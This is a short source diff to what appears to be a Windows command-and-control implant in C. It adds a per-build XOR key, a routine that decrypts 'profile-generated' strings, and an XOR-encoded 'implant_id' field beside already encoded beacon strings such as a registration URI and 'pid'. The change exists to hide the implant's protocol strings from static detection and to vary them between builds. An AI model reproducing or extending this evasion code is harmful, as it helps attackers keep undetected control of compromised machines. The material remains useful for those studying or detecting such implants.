@@ -37,6 +37,18 @@ static inline VOID ZeroString(PCHAR pStr, DWORD dwLen) {
 #  endif
 #endif
 
+// Profile-generated strings use a random per-build XOR key (PROFILE_XOR_KEY);
+// built-in strings fall back to STR_XOR_KEY when no profile was generated.
+#ifndef PROFILE_XOR_KEY
+#define PROFILE_XOR_KEY STR_XOR_KEY
+#endif
+
+static inline PCHAR DecryptProfileString(PCHAR pEncStr, DWORD dwLen) {
+    for (DWORD i = 0; i < dwLen; i++)
+        pEncStr[i] ^= PROFILE_XOR_KEY;
+    return pEncStr;
+}
+
 #ifndef PROFILE_OVERRIDES_URIS
 // "/api/v1/auth" (12 bytes)
 #define ENC_REGISTER_URI_LEN       12
@@ -90,6 +102,10 @@ static CHAR g_EncArch[] = { 0x2C, 0x3F, 0x2E, 0x25, 0x00 };
 // "pid" (3 bytes)
 #define ENC_PID_LEN                3
 static CHAR g_EncPid[] = { 0x3D, 0x24, 0x29, 0x00 };
+
+// "implant_id" (10 bytes)
+#define ENC_IMPLANT_ID_LEN         10
+static CHAR g_EncImplantId[] = { 0x24, 0x20, 0x3D, 0x21, 0x2C, 0x23, 0x39, 0x12, 0x24, 0x29, 0x00 };
 
 // "\"data\":\"" (8 bytes) - JSON parse marker
 #define ENC_DATA_MARKER_LEN        8
